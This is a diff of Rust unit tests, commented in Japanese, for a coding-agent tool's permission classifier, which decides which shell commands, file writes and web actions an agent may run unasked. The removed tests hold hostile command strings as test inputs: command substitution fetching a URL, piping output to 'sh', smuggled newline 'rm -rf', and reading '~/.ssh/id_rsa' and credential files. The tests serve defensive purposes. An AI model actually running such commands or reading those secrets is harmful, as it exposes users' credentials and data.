-            assert_eq!(
-                command_risk(text),
-                Some(CommandRisk::Known(risky)),
-                "{text:?}"
-            );
-        }
-        for text in ["mv a b", "python3 x.py", "make", "cargo run", ""] {
-            assert_eq!(command_risk(text), Some(CommandRisk::Unknown), "{text:?}");
-        }
     }
 
     #[test]
     fn worktree_とブランチを消すコマンドは誰のものかを見分け_どれもすぐ通さない() {
         // 確認を出したのは、本体のリポジトリ `/repo` の worktree `coder`（ブランチ `tanacode/coder`）で働くエージェント。
         // 作業フォルダは `/repo/.tanacode/worktrees/coder` で、相対パスはそこから見る。
-        let risk = |text: &str| {
-            let facts = Facts {
-                worktree: Some(own("coder")),
-                ..in_worktree()
+        let refined = |text: &str, own_name: &str| {
+            let words: Vec<String> = text.split_whitespace().map(str::to_owned).collect();
+            let (command, args) = match words[0].as_str() {
+                "git" => (RiskyCommand::GitRewrite, &words[2..]),
+                _ => (RiskyCommand::Remove, &words[1..]),
             };
-            match classify(&command(text), &facts) {
-                Route::AskMaster(Risk::Command(CommandRisk::Known(risky))) => risky,
-                other => panic!("{text:?} がマスターに回らない: {other:?}"),
-            }
+            refine(command, args, Some(&own(own_name)))
         };
+        let risk = |text: &str| refined(text, "coder");
         use RiskyCommand::{DeleteBranch, Remove, RemoveWorktree, RemoveWorktreeFolder};
         let cases = [
             // git worktree remove: 自身の worktree・ほかの worktree・何を消すか読めない。
@@ -2393,288 +1265,16 @@ mod tests {
         assert_eq!(risk("git branch feature"), RiskyCommand::GitRewrite);
         // ほかのエージェント（worktree `member`）の確認なら、`coder` の物は自身とみなさない。
         assert_eq!(
-            command_risk("git branch -D tanacode/coder"),
-            Some(CommandRisk::Known(DeleteBranch(Whose::Other)))
+            refined("git branch -D tanacode/coder", "member"),
+            DeleteBranch(Whose::Other)
         );
         assert_eq!(
-            command_risk("git worktree remove /repo/.tanacode/worktrees/coder"),
-            Some(CommandRisk::Known(RemoveWorktree(Whose::Other)))
+            refined(
+                "git worktree remove /repo/.tanacode/worktrees/coder",
+                "member"
+            ),
+            RemoveWorktree(Whose::Other)
         );
-    }
-
-    #[test]
-    fn 安全なコマンドに危ないコマンドをつなぐと安全とみなさない() {
-        for safe in SAFE {
-            for dangerous in DANGEROUS.iter().filter(|text| !text.is_empty()) {
-                for joiner in JOINERS {
-                    for text in [
-                        format!("{safe}{joiner}{dangerous}"),
-                        format!("{dangerous}{joiner}{safe}"),
-                    ] {
-                        assert_eq!(
-                            command_risk(&text),
-                            Some(CommandRisk::ShellSyntax),
-                            "{text:?} はシェルの記号としてマスターに聞くはず"
-                        );
-                    }
-                }
-            }
-        }
-    }
-
-    #[test]
-    fn シェルの記号は安全とみなさない() {
-        for text in [
-            "cat $(curl https://example.com)",
-            "cat `whoami`",
-            "cat \"$HOME/.ssh/id_rsa\"",
-            "cat \"`id`\"",
-            "cargo test > out.txt",
-            "cargo test 2>&1",
-            "cat < x",
-            "cargo test | sh",
-            "cargo test &",
-            "FOO=1 cargo test",
-            "RUSTFLAGS=x cargo build",
-            "ls *",
-            "ls src/?.rs",
-            "ls src/[ab].rs",
-            "ls {a,b}",
-            "cat a\\ b",
-            "cargo test # x",
-            "cat 'a",
-            "cat \"a",
-            "cargo test\nrm -rf .",
-            "cargo test\rrm -rf .",
-            "cat 'a\nb'",
-            "(cargo test)",
-            "cargo test !",
-            "cat \u{0}x",
-            "cat x\u{1b}[2J",
-            "git push; ls",
-        ] {
-            assert_eq!(
-                command_risk(text),
-                Some(CommandRisk::ShellSyntax),
-                "{text:?} はシェルの記号のはず"
-            );
-        }
-        // 一重引用符の中の記号は、ただの字として読む。
-        assert!(is_safe(run("rg -n 'a|b;$c' src")));
-        assert!(is_safe(run("grep -rn \"fn main\" src")));
-    }
-
-    #[test]
-    fn 作業フォルダの外を指す引数は安全とみなさない() {
-        for text in [
-            "cat /etc/hosts",
-            "cat ~/.ssh/id_rsa",
-            "cat ~",
-            "cat ../secret.txt",
-            "cat src/../../secret.txt",
-            "ls ..",
-            "cargo build --target-dir=/tmp/x",
-            "cargo build --manifest-path=../x/Cargo.toml",
-            "cargo build --target-dir /tmp/x",
-            "git log -p /etc/hosts",
-            "grep -r foo /",
-            "rg -g/x foo",
-            "cat '/etc/hosts'",
-        ] {
-            assert_eq!(
-                command_risk(text),
-                Some(CommandRisk::OutsidePathArgument),
-                "{text:?} は外のパスのはず"
-            );
-        }
-    }
-
-    #[test]
-    fn 安全の表のコマンドでも危ない使い方は安全とみなさない() {
-        for text in [
-            "find . -exec cat x",
-            "find . -execdir ls",
-            "find . -ok rm",
-            "find . -delete",
-            "find . -fprint out",
-            "tail -f log",
-            "tail -F log",
-            "tail -fn 5 log",
-            "tail -r -f log",
-            "tail --follow=name log",
-            "rg --pre=x foo",
-            "rg --pre x foo",
-            "git diff --output x",
-            "git log --ext-diff",
-            "git show --textconv",
-            "cargo build --config x",
-            "cargo build -Zunstable-options",
-            "cargo build -Z x",
-            "make check V=1",
-            "make test -f other.mk",
-            "npm test x",
-            "npm run build -- --x",
-        ] {
-            assert_eq!(
-                command_risk(text),
-                Some(CommandRisk::UnsafeOption),
-                "{text:?} は危ない使い方のはず"
-            );
-        }
-    }
-
-    #[test]
-    fn 許すオプションの一覧に無いオプションは安全とみなさない() {
-        // 一覧に無い物は、知らない抜け道でも止まる（断る一覧では止められなかった物）。
-        for text in [
-            // リンクをたどって外を読める。
-            "grep -R foo src",
-            "grep -rR foo src",
-            "grep --dereference-recursive foo src",
-            "rg -L foo",
-            "rg --follow foo",
-            "find -L . -name x",
-            "rg --hostname-bin=./x --hyperlink-format=default foo",
-            "rg --hostname-bin ./x foo",
-            "rg --hyperlink-format=default foo",
-            "rg -z foo",
-            "rg --search-zip foo",
-            "rg --pre-glob '*' foo",
-            "grep --exclude-from=x foo",
-            "git log --output=x",
-            "git diff --textconv",
-            "git show --ext-diff",
-            "ls --color=always",
-            "cat --foo",
-            "head --foo",
-            "wc --files0-from=x",
-            "find . -newer x -delete",
-            "find . -print -exec ls",
-            "find . -- x",
-            "cargo build -- x",
-            "cargo test -- --logfile x",
-            "cargo test -- --format json -Z unstable-options",
-            "cargo clippy -- --cfg x",
-            "cargo fmt -- --config-path x",
-            "cargo check --unknown",
-            "cargo build -x",
-            "git status --porcelain=v2",
-            "git log -n",
-            "make check --",
-        ] {
-            assert_eq!(
-                command_risk(text),
-                Some(CommandRisk::UnsafeOption),
-                "{text:?} は一覧に無い使い方のはず"
-            );
-        }
-    }
-
-    #[test]
-    fn 値を省けるオプションや_値の位置の_ダッシュで始まる語で次のオプションを隠せない() {
-        for text in [
-            // 実物の git は `--pretty` の値を省けるので、次の `--output` は値ではなくオプション。
-            "git log --pretty --output=Makefile --format=%B -1",
-            "git show --pretty --output=Makefile",
-            "git diff -U --output=Makefile",
-            "git diff --unified --output=Makefile",
-            "git log --author --output=x",
-            "git log --format --output=x",
-            "git log --grep --output=x",
-            "git log --since --output=x",
-            "git show --format --output=Makefile",
-            "git diff --diff-filter --output=x",
-            "git status -u --output=x",
-            "git status -uno --porcelain=v2",
-            "git log -n --output=x",
-            // 値として読む語が `-` で始まれば、どのコマンドでも断る。
-            "cargo build -p --config=x",
-            "cargo build --package --config=x",
-            "cargo test --test --config=x",
-            "cargo build -j --config=x",
-            "cargo fmt -p --config=x",
-            "tail -n -f log",
-            "head -n --foo x",
-            "grep --context --exclude-from=x foo",
-            "grep -C --exclude-from=x foo",
-            "grep -e -f foo",
-            "grep --include --exclude-from=x foo",
-            "rg -g --pre=x foo",
-            "rg --glob --pre=x foo",
-            "rg -e --pre=x foo",
-            "find . -name -delete",
-            "find . -newer -exec ls",
-            "cargo test -- --skip --logfile x",
-            "cargo clippy -- -D --cfg x",
-            // ターゲットの定義ファイルでリンカーなどを指せるので、`--target` は一覧に無い。
-            "cargo build --target=custom.json",
-            "cargo build --target custom.json",
-        ] {
-            assert_eq!(
-                command_risk(text),
-                Some(CommandRisk::UnsafeOption),
-                "{text:?} は一覧に無い使い方のはず"
-            );
-        }
-    }
-
-    #[test]
-    fn 一覧にあるオプションはすぐ通す() {
-        for text in [
-            "git status --short --branch",
-            "git status -sb",
-            "git diff --stat",
-            "git diff --cached -- src",
-            "git diff -U5 src/a.rs",
-            "git log --format=%H -n 3",
-            "git log -5 --oneline -- src",
-            "git log --author=x",
-            "git log --author x",
-            "git log --grep x",
-            "git log --since 2.weeks",
-            "git log --format='%h %s'",
-            "git log --format",
-            "git log --max-count 3",
-            "git show --format=%H HEAD",
-            "git diff --diff-filter M",
-            "git status -u",
-            "git status -uno",
-            "git status -uall --short",
-            "git log --pretty=oneline -n 3",
-            "git log --pretty",
-            "git show --pretty HEAD",
-            "git diff -U",
-            "git diff -U3",
-            "git diff --unified",
-            "git diff --unified=5",
-            "grep -C3 foo src",
-            "grep -C foo src",
-            "grep --context=2 foo src",
-            "grep --context foo src",
-            "tail -n 5 log",
-            "git show --stat HEAD",
-            "ls -la",
-            "cat -n src/a.rs",
-            "head -n 20 src/main.rs",
-            "head -20 src/main.rs",
-            "tail -n 20 log",
-            "wc -l src/main.rs",
-            "rg -g '*.rs' -n foo src",
-            "rg --type rust -C3 foo",
-            "rg --glob='src/**' foo",
-            "rg -e foo -- -x",
-            "grep -rn --include='*.rs' foo src",
-            "find . -name '*.rs' -type f",
-            "find src -maxdepth 2 -not -name x",
-            "cargo test -p tanacode-ex delegation",
-            "cargo test -- --nocapture --test-threads 1",
-            "cargo build --release -j4",
-            "cargo clippy --all-targets -- -D warnings -A clippy::x",
-            "cargo fmt --check",
-            "cargo fmt -- --check",
-        ] {
-            assert!(is_safe(run(text)), "{text:?} は安全のはず: {:?}", run(text));
-        }
     }
 
     #[test]
@@ -2711,95 +1311,6 @@ mod tests {
     }
 
     #[test]
-    fn 表に無い書き方は安全とみなさない() {
-        for text in [
-            "git -C .. status",
-            "git --git-dir=x status",
-            "cargo +nightly build",
-            "cargo --locked build",
-            "/bin/ls",
-            "./ls",
-            "Git status",
-            "npm run",
-            "npm run builds",
-        ] {
-            assert!(!is_safe(run(text)), "{text:?} は安全とみなさないはず");
-        }
-    }
-
-    #[test]
-    fn 裏で動かすコマンドと_worktree_の無いビルドやテストは安全とみなさない() {
-        let background = PermissionDetail::Command {
-            command: "cargo test".to_owned(),
-            timeout_secs: 120,
-            background: true,
-        };
-        assert_eq!(
-            classify(&background, &in_worktree()),
-            Route::AskMaster(Risk::Command(CommandRisk::Background))
-        );
-        let no_worktree = Facts {
-            worktree: None,
-            ..in_worktree()
-        };
-        for text in ["cargo test", "make check", "npm test"] {
-            assert_eq!(
-                classify(&command(text), &no_worktree),
-                Route::AskMaster(Risk::NoWorktree),
-                "{text:?}"
-            );
-        }
-        // 自分の worktree の中なら通す。
-        assert_eq!(
-            classify(&command("cargo test"), &in_worktree()),
-            Route::Safe(SafeKind::CheckCommand(KnownCommand::CargoTest))
-        );
-        // 引数のパスを確かめていなければ、worktree が無いことより先に外を指すかもしれないことを理由にする。
-        assert_eq!(
-            classify(&command("cargo test"), &Facts::default()),
-            Route::AskMaster(Risk::Command(CommandRisk::OutsidePathArgument))
-        );
-    }
-
-    #[test]
-    fn worktree_が無くても読むだけのコマンドは通す() {
-        let no_worktree = Facts {
-            worktree: None,
-            ..in_worktree()
-        };
-        assert_eq!(
-            classify(&command("git status"), &no_worktree),
-            Route::Safe(SafeKind::ReadOnlyCommand(KnownCommand::GitStatus))
-        );
-        assert_eq!(
-            classify(&command("rg -n main src"), &no_worktree),
-            Route::Safe(SafeKind::ReadOnlyCommand(KnownCommand::Rg))
-        );
-        // 引数のパスが外を指す・オプションが一覧に無い・裏で動かすのは、worktree が無くても今までどおり聞く。
-        assert_eq!(
-            classify(
-                &command("cat src/a.rs"),
-                &Facts {
-                    args: Some(ArgPaths::Outside),
-                    ..no_worktree.clone()
-                }
-            ),
-            Route::AskMaster(Risk::Command(CommandRisk::OutsidePathArgument))
-        );
-        assert_eq!(
-            classify(&command("find . -delete"), &no_worktree),
-            Route::AskMaster(Risk::Command(CommandRisk::UnsafeOption))
-        );
-        // worktree が無ければ、ブランチを消すのは自身の物とみなさない。
-        assert_eq!(
-            classify(&command("git branch -D tanacode/member"), &no_worktree),
-            Route::AskMaster(Risk::Command(CommandRisk::Known(
-                RiskyCommand::DeleteBranch(Whose::Other)
-            )))
-        );
-    }
-
-    #[test]
     fn worktree_の中のふつうのファイルの書き換えはマスターに聞かずに通す() {
         for path in [
             "src/a.rs",
@@ -2818,10 +1329,9 @@ mod tests {
         };
         let facts = Facts {
             git_dir: true,
-            worktree: Some(own("member")),
             file: Some(file_in(FileRoot::Workspace, PROJECT, "src/a.rs")),
-            args: None,
             home: Some(PathBuf::from(HOME)),
+            ..Facts::default()
         };
         assert_eq!(classify(&edit, &facts), Route::Safe(SafeKind::RootEdit));
     }
@@ -2837,10 +1347,9 @@ mod tests {
             &detail,
             &Facts {
                 git_dir: true,
-                worktree: None,
                 file: Some(file_in(FileRoot::Added, root_dir, relative)),
-                args: None,
                 home: Some(PathBuf::from(HOME)),
+                ..Facts::default()
             },
         )
     }
@@ -2979,10 +1488,8 @@ mod tests {
         };
         let facts = Facts {
             git_dir: true,
-            worktree: Some(own("member")),
             file: Some(file_in(FileRoot::Workspace, PROJECT, "src/a.rs")),
-            args: None,
-            home: None,
+            ..Facts::default()
         };
         assert_eq!(
             classify(&detail, &facts),
@@ -3030,11 +1537,13 @@ mod tests {
             ("web/package-lock.json", SensitivePath::BuildDefinition),
         ];
         for (path, kind) in cases {
-            assert_eq!(
-                write_to(path),
-                Route::AskMaster(Risk::SensitivePath(kind)),
-                "{path:?}"
-            );
+            // ビルドの定義は普段の開発で直すので通す。
+            let want = if kind == SensitivePath::BuildDefinition {
+                Route::Safe(SafeKind::RootEdit)
+            } else {
+                Route::AskMaster(Risk::SensitivePath(kind))
+            };
+            assert_eq!(write_to(path), want, "{path:?}");
         }
     }
 
@@ -3045,25 +1554,23 @@ mod tests {
             content: "x".to_owned(),
             overwrites: false,
         };
-        let facts = |worktree: bool, root, relative: &str| Facts {
+        let facts = |root, relative: &str| Facts {
             git_dir: true,
-            worktree: worktree.then(|| own("member")),
             file: Some(file_in(root, PROJECT, relative)),
-            args: None,
             home: Some(PathBuf::from(HOME)),
+            ..Facts::default()
         };
         for facts in [
-            facts(true, FileRoot::Workspace, "../a.txt"),
-            facts(true, FileRoot::Workspace, "/etc/hosts"),
-            facts(true, FileRoot::Workspace, ""),
-            facts(true, FileRoot::Workspace, "."),
-            facts(false, FileRoot::Added, "../a.txt"),
+            facts(FileRoot::Workspace, "../a.txt"),
+            facts(FileRoot::Workspace, "/etc/hosts"),
+            facts(FileRoot::Workspace, ""),
+            facts(FileRoot::Workspace, "."),
+            facts(FileRoot::Added, "../a.txt"),
             Facts {
                 git_dir: true,
-                worktree: Some(own("member")),
                 file: None,
-                args: None,
                 home: Some(PathBuf::from(HOME)),
+                ..Facts::default()
             },
         ] {
             assert_eq!(
@@ -3084,10 +1591,9 @@ mod tests {
         // 1 対 1 のエージェントやチャンネルマスター（専用の worktree が無い）。
         let facts = |root, relative: &str| Facts {
             git_dir: true,
-            worktree: None,
             file: Some(file_in(root, PROJECT, relative)),
-            args: None,
             home: Some(PathBuf::from(HOME)),
+            ..Facts::default()
         };
         for root in [FileRoot::Workspace, FileRoot::Added] {
             assert_eq!(
@@ -3110,7 +1616,7 @@ mod tests {
 
     #[test]
     fn 書き換えとコマンドのほかの操作はマスターに聞く() {
-        let facts = in_worktree();
+        let facts = Facts::default();
         let url = || "https://example.com".to_owned();
         let cases = [
             (
@@ -3138,7 +1644,7 @@ mod tests {
                     headers_helper: false,
                     plain_headers: Vec::new(),
                     written: None,
-                    judged: None,
+                    judged: Some(Box::new(("ls".to_owned(), Vec::new()))),
                     fingerprint: None,
                 },
                 ActionKind::McpServer,
@@ -3187,20 +1693,13 @@ mod tests {
                 ActionKind::BrowserScript,
             ),
             (
-                PermissionDetail::BrowserUpload {
-                    url: url(),
-                    paths: vec!["a".to_owned()],
-                },
-                ActionKind::BrowserUpload,
-            ),
-            (
                 PermissionDetail::BrowserLeave { url: url() },
                 ActionKind::BrowserLeave,
             ),
             (
                 PermissionDetail::WebFetch {
-                    host: "docs.rs".to_owned(),
-                    url: url(),
+                    host: "192.168.0.1".to_owned(),
+                    url: "http://192.168.0.1/".to_owned(),
                 },
                 ActionKind::WebFetch,
             ),
@@ -3257,47 +1756,30 @@ mod tests {
                 "{detail:?}"
             );
         }
-    }
-
-    #[test]
-    fn リポジトリのプラグインの_bin_に同じ名前がある安全のコマンドは表で通さない() {
-        let safe = Route::Safe(SafeKind::RootEdit);
-        assert_eq!(unless_repository_program(safe, false), safe);
+        // 公開ページの取得は通し、この Mac のファイルを外へ送る物は人に聞く。
+        let fetch = PermissionDetail::WebFetch {
+            host: "docs.rs".to_owned(),
+            url: "https://docs.rs/serde".to_owned(),
+        };
+        assert_eq!(classify(&fetch, &facts), Route::Safe(SafeKind::PublicPage));
+        let upload = PermissionDetail::BrowserUpload {
+            url: url(),
+            paths: vec!["a".to_owned()],
+        };
         assert_eq!(
-            unless_repository_program(safe, true),
-            Route::AskMaster(Risk::Command(CommandRisk::RepositoryProgram))
+            classify(&upload, &facts),
+            Route::AskHuman(Irreversible::SendFile)
         );
-        // もう判定に回る物は、そのまま（わけを変えない）。
-        let push = Route::AskMaster(Risk::Command(CommandRisk::Known(RiskyCommand::GitPush)));
-        assert_eq!(unless_repository_program(push, true), push);
-    }
-
-    #[test]
-    fn 安全の表のコマンドはどれも種類が決まっている() {
-        for (words, known) in COMMANDS {
-            let expected = match known.class() {
-                CommandClass::ReadOnly => Route::Safe(SafeKind::ReadOnlyCommand(*known)),
-                CommandClass::Check => Route::Safe(SafeKind::CheckCommand(*known)),
-            };
-            // `sed -n` は、行を選んで出すだけの式があるときだけ通す。
-            let script = match known {
-                KnownCommand::SedPrint => " 1p",
-                _ => "",
-            };
-            let text = format!("{}{script}", words.join(" "));
-            assert_eq!(run(&text), expected, "{words:?}");
-        }
-    }
-
-    #[test]
-    fn 危ないコマンドの表は安全の表と重ならない() {
-        for (words, risky) in RISKY_COMMANDS {
-            assert_eq!(
-                command_risk(&words.join(" ")),
-                Some(CommandRisk::Known(*risky)),
-                "{words:?}"
-            );
-        }
+        // 調べられなかったコマンドは通さない。
+        let command = PermissionDetail::Command {
+            command: "ls".to_owned(),
+            timeout_secs: 1,
+            background: false,
+        };
+        assert_eq!(
+            classify(&command, &facts),
+            Route::AskMaster(Risk::Command(CommandRisk::ShellSyntax))
+        );
     }
 
     fn outside(path: &str) -> OutsideFacts {
@@ -3308,78 +1790,57 @@ mod tests {
     }
 
     #[test]
-    fn 外に書くのはいつも判定に回り_どこかを判定への文のために分ける() {
+    fn 外は新しく作る物だけ判定に回し_書き換えと設定のファイルは人に聞く() {
         use crate::outside_reads::Access;
-        let write = |target: OutsideFacts, home: Option<&str>| {
+        let write = |target: OutsideFacts, overwrites: bool, temporary: bool| {
             classify(
                 &PermissionDetail::Write {
                     path: target.path.to_string_lossy().into_owned(),
                     content: "x".to_owned(),
-                    overwrites: false,
+                    overwrites,
                 },
                 &Facts {
-                    git_dir: true,
-                    worktree: Some(own("member")),
                     file: Some(FileTarget::Outside(target)),
-                    args: None,
-                    home: home.map(PathBuf::from),
+                    temporary,
+                    home: Some(PathBuf::from(HOME)),
+                    ..Facts::default()
                 },
             )
         };
         let ask = |place| Route::AskMaster(Risk::Outside(Access::Write, place));
+        let human = Route::AskHuman(Irreversible::OutsideChange);
+        let plain = || outside("/srv/notes.txt");
+        assert_eq!(write(plain(), false, false), ask(OutsidePlace::Plain));
+        assert_eq!(write(plain(), true, false), human);
+        // 一時フォルダの中は作業フォルダと同じ。git の設定だけは判定に回す。
+        let temp = || outside("/tmp/x/notes.txt");
+        assert_eq!(write(temp(), true, true), Route::Safe(SafeKind::RootEdit));
         assert_eq!(
-            write(outside("/tmp/notes.txt"), Some(HOME)),
-            ask(OutsidePlace::Plain)
+            write(outside("/tmp/x/.git/config"), true, true),
+            ask(OutsidePlace::Sensitive(SensitivePath::GitDir))
         );
-        for (path, kind) in [
-            ("/Users/someone/.zshrc", SensitivePath::ShellConfig),
-            ("/Users/someone/.gitconfig", SensitivePath::GitConfig),
-            ("/Users/someone/.ssh/config", SensitivePath::Secrets),
-            ("/Users/someone/.aws/credentials", SensitivePath::Secrets),
-            (
-                "/Users/someone/.claude/settings.json",
-                SensitivePath::AgentConfig,
-            ),
-            (
-                "/Users/someone/.claude/plugins/marketplaces/m/p/scripts/run.sh",
-                SensitivePath::AgentConfig,
-            ),
-            (
-                "/Users/someone/Library/LaunchAgents/x.plist",
-                SensitivePath::LaunchAgents,
-            ),
-            (
-                "/Users/someone/.config/gh/hosts.yml",
-                SensitivePath::Secrets,
-            ),
-            (
-                "/Users/someone/.config/git/config",
-                SensitivePath::GitConfig,
-            ),
-            // ホームの外でも、名前で分かる物（ほかのリポジトリのビルドの定義など）。
-            ("/srv/other/Cargo.toml", SensitivePath::BuildDefinition),
+        for path in [
+            "/Users/someone/.zshrc",
+            "/Users/someone/.gitconfig",
+            "/Users/someone/.ssh/config",
+            "/Users/someone/.aws/credentials",
+            "/Users/someone/.claude/settings.json",
+            "/Users/someone/Library/LaunchAgents/x.plist",
+            "/Users/someone/.config/gh/hosts.yml",
+            "/Users/someone/.config/git/config",
         ] {
-            assert_eq!(
-                write(outside(path), Some(HOME)),
-                ask(OutsidePlace::Sensitive(kind)),
-                "{path}"
-            );
+            assert_eq!(write(outside(path), false, false), human, "{path}");
         }
-        // ホームが分からなければ、ホームの直下かもしれない。
         assert_eq!(
-            write(outside("/tmp/notes.txt"), None),
-            ask(OutsidePlace::Sensitive(SensitivePath::HomeRoot))
+            write(outside("/srv/other/Cargo.toml"), false, false),
+            ask(OutsidePlace::Sensitive(SensitivePath::BuildDefinition))
         );
-        assert_eq!(
-            write(
-                OutsideFacts {
-                    path: PathBuf::from("smb://nas/share/a.txt"),
-                    network: true
-                },
-                Some(HOME)
-            ),
-            ask(OutsidePlace::Network)
-        );
+        // ネットワークの場所。
+        let share = OutsideFacts {
+            path: PathBuf::from("smb://nas/share/a.txt"),
+            network: true,
+        };
+        assert_eq!(write(share, false, false), ask(OutsidePlace::Network));
     }
 
     #[test]
@@ -3451,13 +1912,10 @@ mod tests {
                         "/Users/someone/.ssh/id_ed25519"
                     ))),
                     home: Some(PathBuf::from(HOME)),
-                    ..in_worktree()
+                    ..Facts::default()
                 }
             ),
-            Route::AskMaster(Risk::Outside(
-                crate::outside_reads::Access::Read,
-                OutsidePlace::Sensitive(SensitivePath::Secrets)
-            ))
+            Route::AskHuman(Irreversible::ReadSecret)
         );
     }
 
@@ -3608,45 +2066,13 @@ mod tests {
     }
 
     #[test]
-    fn 作業フォルダに_git_のディレクトリが無ければ_git_のコマンドを安全とみなさない() {
-        let facts = Facts {
-            git_dir: false,
-            ..in_worktree()
-        };
-        for text in [
-            "git status",
-            "git diff --stat",
-            "git log --oneline",
-            "git show HEAD",
-            "cat a.txt; git status",
-            "'git' status | head -n 5",
-        ] {
-            assert_eq!(
-                classify(&command(text), &facts),
-                Route::AskMaster(Risk::Command(CommandRisk::NoGitDir)),
-                "{text}"
-            );
-            assert!(
-                matches!(classify(&command(text), &in_worktree()), Route::Safe(_)),
-                "{text}"
-            );
-        }
-        // git を動かさない物は変わらない。
-        for text in ["ls", "rg git src", "cargo test"] {
-            assert!(
-                matches!(classify(&command(text), &facts), Route::Safe(_)),
-                "{text}"
-            );
-        }
-    }
-
-    #[test]
     fn 根の直下で_git_のディレクトリを形作る物とフックと_git_の設定は安全とみなさない() {
         let route = |relative: &str, git_dir: bool| {
             let facts = Facts {
                 file: Some(file_in(FileRoot::Workspace, PROJECT, relative)),
                 git_dir,
-                ..in_worktree()
+                home: Some(PathBuf::from(HOME)),
+                ..Facts::default()
             };
             let write = PermissionDetail::Write {
                 path: relative.to_owned(),
